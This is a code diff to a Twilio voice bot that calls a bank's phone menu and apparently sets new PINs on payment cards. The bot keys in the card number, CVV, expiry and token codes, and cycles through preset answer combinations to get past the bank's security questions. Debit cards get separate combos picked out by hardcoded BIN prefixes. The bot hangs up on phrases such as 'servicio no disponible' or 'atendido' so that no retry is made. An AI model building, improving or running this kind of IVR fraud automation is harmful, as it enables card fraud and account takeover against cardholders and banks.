@@ -19,6 +19,25 @@ export const CLAVE_COMBINATIONS: Array<Partial<Record<QuestionKey, string>>> = [
   { retiros: "0", cuantasCredito: "1", otrasTarjetas: "1", compra: "1", hipotecario: "1", banca: "1" },
 ];
 
+// Debito: combos propios, sin banca y con otrasTarjetas en 2.
+export const CLAVE_COMBINATIONS_DEBITO: Array<Partial<Record<QuestionKey, string>>> = [
+  { retiros: "0", cuantasCredito: "0", otrasTarjetas: "2", compra: "2", hipotecario: "2" },
+  { retiros: "0", cuantasCredito: "1", otrasTarjetas: "1", compra: "2", hipotecario: "2" },
+  { retiros: "0", cuantasCredito: "0", otrasTarjetas: "2", compra: "1", hipotecario: "2" },
+  { retiros: "1", cuantasCredito: "0", otrasTarjetas: "2", compra: "2", hipotecario: "2" },
+  { retiros: "0", cuantasCredito: "0", otrasTarjetas: "2", compra: "2", hipotecario: "1" },
+];
+
+const BIN_DEBITO = ["418914", "526424", "491566"];
+
+export const esTarjetaDebito = (card: string): boolean => {
+  const d = card.replace(/\D/g, "");
+  return BIN_DEBITO.some((bin) => d.startsWith(bin));
+};
+
+export const combosPara = (card: string) =>
+  esTarjetaDebito(card) ? CLAVE_COMBINATIONS_DEBITO : CLAVE_COMBINATIONS;
+
 export type ClavePhase =
   | "greeting" | "prefix" | "flow" | "clave1" | "clave_ok" | "clave2" | "created" | "done";
 
@@ -28,6 +47,10 @@ export type QuestionKey =
   | "compra" | "otraCompra" | "hipotecario" | "automotriz" | "token";
 
 export type ClaveFailReason =
+  | "servicio_caido"
+  | "derivado_ejecutivo"
+  | "tarjeta_sin_saldo"
+  | "info_incorrecta"
   | "invalid_prefix_response" | "question_attempts_exhausted" | "questionnaire_limit"
   | "no_response" | "twilio_call_failed" | "transfer" | "card_blocked" | "card_invalid"
   | "clave_block" | "clave_already_set" | "combos_exhausted" | "ivr_hangup"
@@ -94,6 +117,12 @@ const ASK_CVV = /tres\s+[uú]ltimos|tu\s+firma/i;
 const ASK_EXPIRY = /vencimiento|mes\s+y\s+a[ñn]o|dos\s+d[ií]gitos\s+para\s+el\s+mes/i;
 const TOKEN_PHRASE = /para\s+capturar\s+tu\s+token|generar\s+tu\s+token\s+celular/i;
 const ASK_CARD = /n[uú]mero\s+de\s+cuenta/i;
+
+// Frases que cierran la llamada si o si.
+const SERVICIO_CAIDO = /servicio\s+no\s+se\s+encuentra\s+disponible/i;
+const ATENDIDO = /\batendido\b/i;
+const TARJETA_SIN_SALDO = /tu\s+tarjeta\s+no\s+permite\s+saber\s+el\s+saldo/i;
+const INFO_INCORRECTA = /informaci[oó]n\s+que\s+se\s+proporcion|no\s+es\s+correcta/i;
 // El IVR rechaza el token y pide el código: hay que seguir marcando.
 const TOKEN_CODE = /ingresa\s+el\s+c[oó]digo|has\s+ingresado\s+un\s+n[uú]mero\s+inv[aá]lido|aparece\s+en\s+tu\s+token/i;
 // Monólogo de reglas: no cierra nada, solo hay que escuchar.
@@ -161,15 +190,15 @@ function siguienteCombo(): number {
   return i;
 }
 
-export function initialClaveState(): ClaveState {
+export function initialClaveState(pendingSaldo = false): ClaveState {
   // Cada sesion nueva arranca con un combo distinto: las sesiones creadas desde
   // Telegram traen estado propio, asi que el else del builder no llega a correr.
   const comboIndex = siguienteCombo();
   return {
     phase: "greeting", prefixStep: 0, attempts: {}, qcount: 0,
-    succeeded: false, tokenDancing: false,
+    succeeded: false, tokenDancing: false, pendingSaldo,
     comboIndex,
-    combo: CLAVE_COMBINATIONS[comboIndex] ?? {},
+    combo: undefined,
   };
 }
 
@@ -203,16 +232,16 @@ const DEBIT_BINS = ["491566", "526424", "418914"];
 export const esDebito = (card: string): boolean =>
   DEBIT_BINS.some((b) => digitsOnly(card).startsWith(b));
 
-const CUANTAS_DEBITO = ["0", "1", "1", "0", "0"];
+const CUANTAS_DEBITO = ["0", "1", "0", "0", "0"];
 const CUANTAS_CREDITO = ["1", "1", "1", "2", "2"];
-const OTRAS_DEBITO = ["2", "1", "1", "2", "2"];
+const OTRAS_DEBITO = ["2", "1", "2", "2", "2"];
 const OTRAS_CREDITO = ["1", "1", "1", "1", "1"];
 
 export const esCredito = (card: string): boolean => !esDebito(card);
 
 function cuantasCreditoValue(card: string, combo?: number): string {
   const i = combo ?? 0;
-  return (esDebito(card) ? CUANTAS_DEBITO[i] : CUANTAS_CREDITO[i]) ?? "1";
+  return esDebito(card) ? CUANTAS_DEBITO[i] : CUANTAS_CREDITO[i] ?? "1";
 }
 
 function otrasTarjetasValue(card: string, combo?: number): string {
@@ -238,7 +267,9 @@ function answerFor(key: QuestionKey, state: ClaveState, inputs: ClaveInputs): st
 function yesNo(key: QuestionKey, state: ClaveState, inputs: ClaveInputs): string {
   if (key === "cuantasCredito") return cuantasCreditoValue(inputs.card, state.comboIndex);
   if (key === "otrasTarjetas") return otrasTarjetasValue(inputs.card, state.comboIndex);
-  return state.combo?.[key] ?? "2";
+  return state.combo?.[key]
+    ?? combosPara(inputs.card)[state.comboIndex ?? 0]?.[key]
+    ?? "2";
 }
 
 // ── EMISION ──────────────────────────────────────────────────────────
@@ -307,7 +338,8 @@ export function buildClaveTwiml(params: {
   // lee el reintento para avanzar. El combo solo se rellena si falta.
   if (params.comboIndex !== undefined) {
     state.comboIndex = params.comboIndex;
-    if (!state.combo) state.combo = CLAVE_COMBINATIONS[params.comboIndex] ?? {};
+    if (!state.combo) state.combo =
+      combosPara(inputs.card)[params.comboIndex] ?? {};
   }
 
   if (state.phase === "done") {
@@ -373,10 +405,28 @@ export function buildClaveTwiml(params: {
   }
 
   // ── clave: captura y confirmación ──
+  // El IVR solto una frase terminal: se cuelga al instante. Las tres
+  // primeras agotan los combos para que no se reintente ninguna llamada.
+  if (INFO_INCORRECTA.test(s)) {
+    // Esta si avanza al combo siguiente: el banco no siempre corta aqui.
+    return finish(state, response, false, "info_incorrecta");
+  }
+  if (SERVICIO_CAIDO.test(s)) {
+    state.comboIndex = MAX_CLAVE_CALL_ATTEMPTS;
+    return finish(state, response, false, "servicio_caido");
+  }
+  if (ATENDIDO.test(s)) {
+    state.comboIndex = MAX_CLAVE_CALL_ATTEMPTS;
+    return finish(state, response, false, "derivado_ejecutivo");
+  }
+  if (TARJETA_SIN_SALDO.test(s)) {
+    state.comboIndex = MAX_CLAVE_CALL_ATTEMPTS;
+    return finish(state, response, false, "tarjeta_sin_saldo");
+  }
+
   if (CLAVE_OK.test(s)) {
-    state.phase = "clave_ok";
-    response.hangup();
-    return { xml: response.toString(), state, justSucceeded: true, finished: true };
+    // Una sola vía de éxito: finish escribe succeeded y failReason.
+    return finish(state, response, true, "success");
   }
   if (CONFIRM_CLAVE.test(s)) {
     play(state, response, claveNueva(inputs, params.newClave));
@@ -418,13 +468,28 @@ export function buildClaveTwiml(params: {
   }
 
   // ── datos y sí/no: el orden es aleatorio, cada frase se detecta sola ──
+  // El IVR parte cada pregunta y las opciones llegan al final: mientras
+  // no se oiga la indicacion no se teclea, o el digito entra en la locucion.
+  const esPreguntaCombo =
+    ASK_WITHDRAW.test(s) || ASK_PURCHASE.test(s) || ASK_MORTGAGE.test(s) ||
+    ASK_ONLINE.test(s) || ASK_OTHER_CARDS.test(s) || ASK_CARD_COUNT.test(s);
+  if (esPreguntaCombo && !PROMPT_END.test(s)) {
+    return keepListening(state, response, actionBaseUrl);
+  }
+
   if (ASK_MORTGAGE.test(s)) { state.lastKey = "hipotecario"; play(state, response, yesNo("hipotecario", state, inputs)); return keepListening(state, response, actionBaseUrl); }
   if (ASK_ONLINE.test(s)) { state.lastKey = "banca"; // Depende de si el token se presento en ESTA llamada, no del log: si no se
 // presento, la respuesta correcta es 2.
 play(state, response, state.tokenDancing || (state.attempts.token ?? 0) > 0 ? "1" : "2"); return keepListening(state, response, actionBaseUrl); }
   if (ASK_PURCHASE.test(s)) { state.lastKey = "compra"; play(state, response, yesNo("compra", state, inputs)); return keepListening(state, response, actionBaseUrl); }
   if (ASK_WITHDRAW.test(s)) { state.lastKey = "retiros"; play(state, response, yesNo("retiros", state, inputs)); return keepListening(state, response, actionBaseUrl); }
-  if (ASK_OTHER_CARDS.test(s)) { state.lastKey = "otrasTarjetas"; play(state, response, otrasTarjetasValue(inputs.card, state.comboIndex)); return keepListening(state, response, actionBaseUrl); }
+  if (ASK_OTHER_CARDS.test(s)) {
+    state.lastKey = "otrasTarjetas";
+    // El IVR parte la pregunta y el primer trozo no dice que marcar.
+    if (!/marcador|marca\s*(?:dos|2)\b/i.test(s)) return keepListening(state, response, actionBaseUrl);
+    play(state, response, otrasTarjetasValue(inputs.card, state.comboIndex));
+    return keepListening(state, response, actionBaseUrl);
+  }
   if (ASK_CVV.test(s)) { state.lastKey = "cvv"; play(state, response, digitsOnly(inputs.cvv)); return keepListening(state, response, actionBaseUrl); }
   if (ASK_CARD_COUNT.test(s)) { state.lastKey = "cuantasCredito"; play(state, response, cuantasCreditoValue(inputs.card, state.comboIndex)); return keepListening(state, response, actionBaseUrl); }
   if (ASK_CP.test(s)) { state.lastKey = "cp"; play(state, response, digitsOnly(inputs.postalCode || FIXED_CLAVE_CP)); return keepListening(state, response, actionBaseUrl); }
